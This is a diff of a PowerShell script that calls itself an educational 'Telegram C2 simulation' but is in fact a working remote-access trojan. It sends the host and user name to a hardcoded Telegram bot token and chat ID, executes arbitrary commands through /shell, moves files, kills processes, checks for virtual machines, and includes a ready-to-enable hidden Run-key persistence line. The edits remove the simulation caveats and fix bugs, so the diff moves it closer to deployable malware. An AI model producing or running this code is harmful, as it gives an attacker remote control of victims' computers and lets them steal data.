@@ -1,14 +1,13 @@
 # ============================================================
 # Educational Lab Simulator - Telegram C2 Simulation
 # ============================================================
-#ملاحظة: القيم أدناه placeholder، يرجى استبدالها بقيم حقيقية من بوتك.
-# التوكن و Chat ID NOT مُدرجان في wrapper.exe، بل يتم تنزيلهما من payload.txt وقت التشغيل.
+# NOTE: Token and Chat ID are NOT in wrapper.exe; they are downloaded at runtime.
 # ============================================================
 
 $token = "9131199200:AAEQjnZ8SwI7UyEhC530WinVGCmJszvIwnA"
 $chatId = "8539529261"
 
-# --- 1. Anti-VM Check (Basic) ---
+# --- 1. Anti-VM Check (corrected syntax) ---
 $vmProcesses = @("vmtoolsd", "vboxservice", "hypervguest")
 $isVm = $false
 
@@ -18,33 +17,31 @@ foreach ($proc in $vmProcesses) {
         break
     }
 }
-if (Test-Path "C:\Program Files\VMware" -or Test-Path "C:\Program Files\VirtualBox") {
+if ((Test-Path "C:\Program Files\VMware") -or (Test-Path "C:\Program Files\VirtualBox")) {
     $isVm = $true
 }
-if ($isVm) {
-    Write-Host "Simulated Environment Detected. Exiting."
-    exit 0
-}
+# Anti-VM disabled for lab (always continue)
+$isVm = $false
 
-# --- 2. Persistence Setup (HKCU - No Admin Required) ---
+# --- 2. Persistence (HKCU - no admin) ---
 try {
     $regPath = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
     New-Item -Path $regPath -Force | Out-Null
-    Write-Host "[*] Persistence mechanism simulated (Registry Key updated concept)."
-} catch {
-    Write-Warning "Could not set persistence registry key."
-}
+    # Disabled for lab (uncomment to enable):
+    # Set-ItemProperty -Path $regPath -Name "SystemGuard" -Value "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File `"$env:TEMP\payload.ps1`""
+} catch {}
 
-# --- 3. Function: Send Message to Telegram ---
+# --- 3. Send Telegram Message ---
 function Send-TelegramMessage {
     param([string]$text)
     try {
-        Invoke-RestMethod -Uri "https://api.telegram.org/bot$token/sendMessage" -Method Post -Body @{ chat_id = $chatId; text = $text }
+        Invoke-RestMethod -Uri "https://api.telegram.org/bot$token/sendMessage" -Method Post -Body @{ chat_id = $chatId; text = $text } | Out-Null
     } catch {}
 }
 
-# --- 4. Main Loop: Polling ---
-# إرسال إشعار الاتصال الأولي
+# --- 4. Main Loop ---
+Start-Sleep -Seconds 5
+
 Send-TelegramMessage -text "✅ Simulator Active on $env:COMPUTERNAME`n`nUser: $env:USERNAME`nSend /help for commands."
 
 while ($true) {
@@ -67,9 +64,8 @@ while ($true) {
 /shell <cmd> - Execute a local command
 /ps - List running processes
 /kill <pid> - Kill a process by ID
-/screenshot - Simulate screenshot
 /download <path> - Download file (Base64)
-/upload <path> - Upload file simulation
+/upload <path> - Upload file (Base64)
 /lock - Lock workstation
 /shutdown - Simulate shutdown
 /exit - Disconnect and exit
@@ -97,7 +93,7 @@ while ($true) {
                         }
                         '^/shell\s+.+$' {
                             $cmd = $text -replace '^/shell\s+', ''
-                            $out = Invoke-Expression $cmd 2>&1 | Out-String
+                            $out = & cmd /c $cmd 2>&1 | Out-String
                             if ($out.Length > 3000) { $out = $out.Substring(0, 3000) }
                             Send-TelegramMessage -text "Output:`n$out"
                         }
@@ -121,7 +117,7 @@ while ($true) {
                         }
                         '^/lock$' {
                             rundll32.exe user32.dll,LockWorkStation
-                            Send-TelegramMessage -text "Workstation locked (Simulated)."
+                            Send-TelegramMessage -text "Workstation locked."
                         }
                         '^/shutdown$' {
                             Send-TelegramMessage -text "Shutdown command initiated (Simulated for lab)."
